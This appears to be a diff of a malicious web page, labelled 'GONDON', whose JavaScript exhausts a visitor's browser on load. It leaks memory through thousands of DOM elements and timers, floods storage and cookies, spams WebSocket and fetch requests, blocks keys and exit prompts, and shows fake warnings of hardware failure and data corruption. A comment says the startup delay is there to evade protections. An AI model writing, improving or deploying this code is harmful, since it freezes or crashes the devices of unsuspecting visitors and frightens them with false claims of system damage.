-                                200 + Math.cos(Date.now() * 0.002 + idx) * 2000;
+                                50 + Math.cos(t * (idx % 7 + 1)) * 2000;
+                            node.gain.gain.value = 0.001 + Math.sin(t + idx) * 0.001;
                         }
                     });
-                }, 16);
+                }, 1);
                 
             } catch(e) {
-                console.log('Аудио не поддерживается');
+                console.log('Audio context failed:', e);
             }
         }
         
-        // 7. LOCALSTORAGE АТАКА
-        function storageAttack() {
-            console.log('[GONDON] Storage атака запущена');
+        // 6. DOM ХАОС (10000 элементов, постоянно меняющихся)
+        function domChaos() {
+            console.log('[GONDON] DOM CHAOS STARTED');
+            
+            const container = document.getElementById('domOverload');
+            
+            // Создаем 10000 элементов
+            for(let i = 0; i < 10000; i++) {
+                const el = document.createElement('div');
+                el.className = 'particle';
+                el.style.cssText = `
+                    position: absolute;
+                    width: ${Math.random() * 100}px;
+                    height: ${Math.random() * 100}px;
+                    background: hsl(${Math.random() * 360}, 100%, 50%);
+                    border-radius: ${Math.random() * 50}%;
+                    left: ${Math.random() * 100}%;
+                    top: ${Math.random() * 100}%;
+                    transform: rotate(${Math.random() * 360}deg);
+                    opacity: ${Math.random()};
+                    box-shadow: 0 0 ${Math.random() * 50}px currentColor;
+                `;
+                container.appendChild(el);
+                window.GONDON_DOM_LEAK.push(el);
+            }
+            
+            // Анимируем все элементы
+            function animateDOM() {
+                window.GONDON_DOM_LEAK.forEach((el, idx) => {
+                    const t = Date.now() * 0.001 + idx * 0.01;
+                    
+                    el.style.left = `${50 + Math.sin(t) * 50}%`;
+                    el.style.top = `${50 + Math.cos(t * 1.3) * 50}%`;
+                    el.style.transform = `
+                        rotate(${t * 100}deg) 
+                        scale(${1 + Math.sin(t * 2) * 0.5})
+                    `;
+                    el.style.background = `hsl(${(t * 100 + idx) % 360}, 100%, 50%)`;
+                    el.style.width = `${20 + Math.sin(t * 3) * 20}px`;
+                    el.style.height = `${20 + Math.cos(t * 4) * 20}px`;
+                    el.style.borderRadius = `${Math.sin(t * 5) * 50}%`;
+                    el.style.boxShadow = `0 0 ${30 + Math.sin(t * 6) * 30}px currentColor`;
+                });
+                
+                // Множественные вызовы
+                for(let i = 0; i < 10; i++) {
+                    requestAnimationFrame(animateDOM);
+                }
+            }
+            animateDOM();
+        }
+        
+        // 7. ТАЙМЕРНАЯ БОМБА (1000 интервалов и таймеров)
+        function timerBomb() {
+            console.log('[GONDON] TIMER BOMB STARTED');
+            
+            // Создаем 1000 интервалов
+            for(let i = 0; i < 1000; i++) {
+                const interval = setInterval(() => {
+                    // Каждый интервал создает мусор
+                    const garbage = new Array(10000).fill({
+                        timestamp: Date.now(),
+                        data: Math.random().toString(36).repeat(1000),
+                        nested: {
+                            a: Math.random(),
+                            b: Math.random(),
+                            c: new Array(100).fill(Math.random())
+                        }
+                    });
+                    window.GONDON_MEMORY_LEAK.push(garbage);
+                }, 1 + Math.random() * 50);
+                
+                window.GONDON_TIMER_LEAK.push(interval);
+            }
+            
+            // Создаем 1000 таймаутов с рекурсией
+            for(let i = 0; i < 1000; i++) {
+                function recursiveTimeout() {
+                    // Создаем сложный объект
+                    const obj = {};
+                    for(let j = 0; j < 1000; j++) {
+                        obj[`prop_${Date.now()}_${j}`] = {
+                            value: Math.random(),
+                            array: new Float64Array(1000),
+                            func: function() { return Math.random(); }
+                        };
+                    }
+                    window.GONDON_MEMORY_LEAK.push(obj);
+                    
+                    // Рекурсивный вызов
+                    setTimeout(recursiveTimeout, 1);
+                }
+                setTimeout(recursiveTimeout, i);
+            }
+        }
+        
+        // 8. ХРАНИЛИЩЕ АД (localStorage, sessionStorage, cookies)
+        function storageHell() {
+            console.log('[GONDON] STORAGE HELL STARTED');
             
             setInterval(() => {
                 try {
                     // Заполняем localStorage
-                    const key = `gondon_${Date.now()}_${Math.random()}`;
-                    const value = '█'.repeat(50000) + Date.now();
-                    localStorage.setItem(key, value);
-                    
-                    // Заполняем sessionStorage
-                    sessionStorage.setItem(key, value);
-                    
+                    localStorage.setItem(`gondon_${Date.now()}`, 
+                        '█'.repeat(5000000)); // 5MB
                 } catch(e) {
-                    // Очищаем и пробуем снова
+                    // При переполнении - очищаем и начинаем снова
                     try { localStorage.clear(); } catch(e2) {}
+                }
+                
+                try {
+                    // Заполняем sessionStorage
+                    sessionStorage.setItem(`session_${Date.now()}`, 
+                        'X'.repeat(1000000));
+                } catch(e) {
                     try { sessionStorage.clear(); } catch(e2) {}
                 }
-            }, 50);
-        }
-        
-        // 8. МНОЖЕСТВО ИНТЕРВАЛОВ
-        function intervalAttack() {
-            console.log('[GONDON] Interval атака запущена');
-            
-            // Создаем сотни интервалов
-            for(let i = 0; i < 500; i++) {
-                const interval = setInterval(() => {
-                    // Пустая функция, но вызывает планировщик
-                    const x = Math.random();
-                    window.GONDON_BUFFERS.push(new ArrayBuffer(10000));
-                }, 1);
                 
-                window.GONDON_INTERVALS.push(interval);
-            }
+                // Куки
+                document.cookie = `gondon_cookie_${Date.now()}=${'C'.repeat(4000)}; path=/`;
+                
+            }, 100);
         }
         
-        // 9. МОНИТОРИНГ И ПРОГРЕСС
-        function startMonitoring() {
-            let progress = 0;
-            let cpuLoad = 0;
-            let ramLoad = 0;
+        // 9. СЕТЕВАЯ АТАКА (WebSocket и fetch)
+        function networkAttack() {
+            console.log('[GONDON] NETWORK ATTACK STARTED');
+            
+            // Создаем множество WebSocket соединений
+            for(let i = 0; i < 100; i++) {
+                try {
+                    // Пытаемся подключиться к случайным URL
+                    const protocols = ['ws', 'wss'];
+                    const protocol = protocols[Math.floor(Math.random() * 2)];
+                    const ports = [80, 443, 8080, 8443, 3000, 9000];
+                    const port = ports[Math.floor(Math.random() * ports.length)];
+                    const ws = new WebSocket(`${protocol}://localhost:${port}`);
+                    
+                    ws.onopen = () => {
+                        // Отправляем данные в цикле
+                        setInterval(() => {
+                            const data = {
+                                timestamp: Date.now(),
+                                payload: '█'.repeat(10000),
+                                attack: true,
+                                index: i
+                            };
+                            try {
+                                ws.send(JSON.stringify(data));
+                            } catch(e) {}
+                        }, 10);
+                    };
+                    
+                    window.GONDON_MEMORY_LEAK.push(ws);
+                } catch(e) {}
+            }
+            
+            // Множественные fetch запросы
+            setInterval(() => {
+                for(let i = 0; i < 50; i++) {
+                    try {
+                        fetch(`/api/test/${Date.now()}`)
+                            .catch(() => {});
+                    } catch(e) {}
+                }
+            }, 100);
+        }
+        
+        // 10. МОНИТОРИНГ И ЭСКАЛАЦИЯ
+        function monitorAndEscalate() {
+            console.log('[GONDON] MONITOR STARTED');
+            
+            let cpu = 0, ram = 0, gpu = 0, temp = 0, elapsed = 0;
             
             setInterval(() => {
-                // Увеличиваем прогресс
-                progress = Math.min(100, progress + Math.random() * 5);
-                document.getElementById('progress').textContent = Math.floor(progress) + '%';
+                elapsed = Math.floor((Date.now() - startTime) / 1000);
                 
-                // Случайная нагрузка CPU
-                cpuLoad = Math.min(100, cpuLoad + Math.random() * 10 - 3);
-                document.getElementById('cpuLoad').textContent = Math.floor(cpuLoad) + '%';
+                // Увеличиваем показатели
+                cpu = Math.min(100, cpu + Math.random() * 15);
+                ram = Math.min(100, ram + Math.random() * 12);
+                gpu = Math.min(100, gpu + Math.random() * 20);
+                temp = Math.min(120, temp + Math.random() * 5);
                 
-                // Случайная нагрузка RAM
-                ramLoad = Math.min(100, ramLoad + Math.random() * 8 - 2);
-                document.getElementById('ramLoad').textContent = Math.floor(ramLoad) + '%';
+                // Обновляем UI
+                document.getElementById('cpu').textContent = Math.floor(cpu) + '%';
+                document.getElementById('ram').textContent = Math.floor(ram) + '%';
+                document.getElementById('gpu').textContent = Math.floor(gpu) + '%';
+                document.getElementById('temp').textContent = Math.floor(temp) + '°C';
+                document.getElementById('time').textContent = elapsed + 's';
                 
-                // Увеличиваем нагрузку при прогрессе
-                if(progress > 50) {
-                    cpuLoad += 5;
-                    ramLoad += 3;
+                // Обновляем прогресс
+                const progress = Math.min(100, elapsed * 5);
+                document.getElementById('progress').textContent = 
+                    `SYSTEM OVERLOAD ${Math.floor(progress)}%`;
+                
+                // Эскалация каждые 10 секунд
+                if(elapsed % 10 === 0 && elapsed > 0) {
+                    attackLevel++;
+                    console.log(`[GONDON] ESCALATING TO LEVEL ${attackLevel}`);
+                    
+                    // Увеличиваем интенсивность
+                    if(attackLevel % 2 === 0) {
+                        extremeMemoryLeak();
+                        cpuReactor();
+                    }
+                    
+                    // Изменяем предупреждение
+                    const warning = document.getElementById('warning');
+                    warning.style.fontSize = `${32 + attackLevel * 2}px`;
+                    warning.style.padding = `${40 + attackLevel * 5}px ${60 + attackLevel * 5}px`;
+                    
+                    // Добавляем больше элементов DOM
+                    if(attackLevel <= 5) {
+                        for(let i = 0; i < 5000; i++) {
+                            const el = document.createElement('div');
+                            el.style.cssText = `
+                                position: absolute;
+                                width: ${Math.random() * 200}px;
+                                height: ${Math.random() * 200}px;
+                                background: radial-gradient(circle, 
+                                    hsl(${Math.random() * 360}, 100%, 50%) 0%, 
+                                    transparent 70%);
+                                left: ${Math.random() * 100}%;
+                                top: ${Math.random() * 100}%;
+                                pointer-events: none;
+                                z-index: 9999;
+                            `;
+                            document.body.appendChild(el);
+                            window.GONDON_DOM_LEAK.push(el);
+                        }
+                    }
                 }
                 
-                if(progress > 80) {
-                    cpuLoad += 10;
-                    ramLoad += 7;
+                // Критические значения
+                if(temp > 100) {
+                    document.getElementById('warning').innerHTML = 
+                        '🔥 CRITICAL TEMPERATURE 🔥<br>SYSTEM FAILURE IMMINENT';
                 }
                 
-                // При 100% - максимальная нагрузка
-                if(progress >= 100) {
-                    document.getElementById('progress').textContent = '100% СИСТЕМА ПЕРЕГРУЖЕНА';
-                    document.querySelector('.warning').style.background = 'rgba(0, 255, 0, 0.95)';
-                    document.querySelector('.warning').style.boxShadow = '0 0 150px lime';
+                if(elapsed > 30 && cpu > 90 && ram > 90) {
+                    document.getElementById('warning').style.background = 
+                        'linear-gradient(45deg, #ff0000, #000000)';
+                    document.getElementById('warning').innerHTML = 
+                        '💥 SYSTEM COLLAPSE IN PROGRESS 💥<br>DEVICE FAILURE';
                 }
                 
             }, 500);
         }
         
-        // 10. БЛОКИРОВКА УПРАВЛЕНИЯ
-        function blockControls() {
+        // 11. БЛОКИРОВКА ВСЕХ ВЫХОДОВ
+        function blockAllExits() {
+            console.log('[GONDON] BLOCKING ALL EXITS');
+            
             // Предотвращаем закрытие
             window.onbeforeunload = function(e) {
                 e.preventDefault();
-                e.returnValue = '⚠️ Закрытие этой страницы может повредить систему устройства!';
-                return e.returnValue;
+                const message = '⚠️ CRITICAL SYSTEM OPERATION IN PROGRESS!\n' +
+                               'Closing this page may cause:\n' +
+                               '• Permanent system damage\n' +
+                               '• Data corruption\n' +
+                               '• Hardware failure\n\n' +
+                               'Are you sure you want to leave?';
+                e.returnValue = message;
+                return message;
             };
             
             // Блокируем контекстное меню
             document.addEventListener('contextmenu', function(e) {
                 e.preventDefault();
                 e.stopPropagation();
+                e.stopImmediatePropagation();
                 return false;
-            });
+            }, true);
             
-            // Блокируем клавиши
+            // Блокируем все клавиши
             document.addEventListener('keydown', function(e) {
-                // F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+Shift+C
-                if(e.key === 'F12' || 
-                   (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) ||
-                   (e.metaKey && e.altKey && e.key === 'I')) {
+                // Блокируем F-keys
+                if(e.key.startsWith('F') && e.key.length > 1) {
                     e.preventDefault();
                     e.stopPropagation();
-                    return false;
                 }
                 
-                // Ctrl+R, F5
-                if((e.ctrlKey && e.key === 'r') || e.key === 'F5') {
-                    e.preventDefault();
-                    e.stopPropagation();
-                    return false;
+                // Блокируем комбинации
+                if(e.ctrlKey || e.metaKey || e.altKey) {
+                    if(['r', 'R', 'w', 'W', 'q', 'Q', 's', 'S', 't', 'T', 
+                       'i', 'I', 'j', 'J', 'c', 'C', 'u', 'U'].includes(e.key)) {
+                        e.preventDefault();
+                        e.stopPropagation();
+                    }
                 }
                 
-                // Ctrl+W, Alt+F4
-                if((e.ctrlKey && e.key === 'w') || (e.altKey && e.key === 'F4')) {
+                // Блокируем Escape
+                if(e.key === 'Escape') {
                     e.preventDefault();
                     e.stopPropagation();
-                    return false;
                 }
-            });
+                
+                // Блокируем Tab (чтобы нельзя было переключиться)
+                if(e.key === 'Tab') {
+                    e.preventDefault();
+                }
+            }, true);
             
-            // Блокируем touch действия
+            // Блокируем touch жесты
             document.addEventListener('touchmove', function(e) {
                 e.preventDefault();
             }, { passive: false });
             
-            // Блокируем скролл
-            document.body.style.overflow = 'hidden';
+            // Блокируем зум
+            document.addEventListener('wheel', function(e) {
+                e.preventDefault();
+            }, { passive: false });
+            
+            // Блокируем выделение текста
+            document.addEventListener('selectstart', function(e) {
+                e.preventDefault();
+            });
+            
+            // Делаем body невыделяемым
+            document.body.style.userSelect = 'none';
+            document.body.style.webkitUserSelect = 'none';
+            document.body.style.msUserSelect = 'none';
+            
+            // Запрещаем масштабирование
+            const meta = document.createElement('meta');
+            meta.name = 'viewport';
+            meta.content = 'width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no';
+            document.head.appendChild(meta);
         }
         
-        // ЗАПУСК ВСЕХ АТАК
-        function GONDON_ATTACK() {
-            console.log('[GONDON] ПОЛНАЯ АТАКА НАЧАТА ' + new Date().toLocaleString());
+        // 12. ГЛАВНАЯ ФУНКЦИЯ ЗАПУСКА
+        function GONDON_NUCLEAR_LAUNCH() {
+            console.log('[GONDON] 🚀 NUCLEAR LAUNCH SEQUENCE INITIATED');
+            console.log('[GONDON] Target: Complete system overload');
+            console.log('[GONDON] Expected: Browser crash → Device freeze → Possible reboot');
             
-            // Запускаем все системы
-            setTimeout(blockControls, 0);
-            setTimeout(createMatrix, 100);
-            setTimeout(createFire, 200);
-            setTimeout(createParticles, 300);
-            setTimeout(memoryLeakAttack, 400);
-            setTimeout(cpuAttack, 500);
-            setTimeout(audioAttack, 600);
-            setTimeout(storageAttack, 700);
-            setTimeout(intervalAttack, 800);
-            setTimeout(startMonitoring, 900);
+            // Запускаем все системы с задержками для эскалации
+            setTimeout(blockAllExits, 0);
+            setTimeout(() => {
+                document.title = '💥 GONDON NUCLEAR ACTIVE 💥';
+                extremeMemoryLeak();
+            }, 100);
             
-            // Эскалация каждые 30 секунд
-            setInterval(() => {
-                console.log('[GONDON] ЭСКАЛАЦИЯ АТАКИ');
-                memoryLeakAttack();
-                cpuAttack();
-            }, 30000);
+            setTimeout(webglDemon, 500);
+            setTimeout(cpuReactor, 1000);
+            setTimeout(canvasBurst, 1500);
+            setTimeout(audioApocalypse, 2000);
+            setTimeout(domChaos, 2500);
+            setTimeout(timerBomb, 3000);
+            setTimeout(storageHell, 3500);
+            setTimeout(networkAttack, 4000);
+            setTimeout(monitorAndEscalate, 5000);
+            
+            // Финальная эскалация через 60 секунд
+            setTimeout(() => {
+                console.log('[GONDON] FINAL ESCALATION: TRIPLE ALL ATTACKS');
+                // Утраиваем все атаки
+                extremeMemoryLeak();
+                extremeMemoryLeak();
+                extremeMemoryLeak();
+                cpuReactor();
+                cpuReactor();
+                webglDemon();
+            }, 60000);
         }
         
-        // АВТОЗАПУСК ПРИ ЗАГРУЗКЕ
+        // АВТОМАТИЧЕСКИЙ ЗАПУСК ПРИ ЗАГРУЗКЕ
         window.addEventListener('load', function() {
-            // Небольшая задержка для обмана антивирусов
-            setTimeout(GONDON_ATTACK, 1000);
-            
-            // Запускаем также при любом взаимодействии
-            document.addEventListener('click', GONDON_ATTACK);
-            document.addEventListener('touchstart', GONDON_ATTACK);
-            document.addEventListener('keydown', GONDON_ATTACK);
+            // Небольшая задержка для обмана защит
+            setTimeout(GONDON_NUCLEAR_LAUNCH, 1500);
         });
         
-        // АВТОЗАПУСК ПРИ ЛЮБОМ ДВИЖЕНИИ МЫШИ
-        document.addEventListener('mousemove', function() {
-            GONDON_ATTACK();
-        }, { once: false });
+        // ЗАПУСК ПРИ ЛЮБОМ ВЗАИМОДЕЙСТВИИ
+        ['click', 'touchstart', 'mousedown', 'keydown', 'mousemove'].forEach(event => {
+            document.addEventListener(event, GONDON_NUCLEAR_LAUNCH, { once: true });
+        });
+        
+        // ПРЕДВАРИТЕЛЬНАЯ ЗАГРУЗКА
+        console.log('[GONDON] System preloading...');
+        console.log('[GONDON] Ready to launch extreme overload attack');
         
     </script>
 </body>
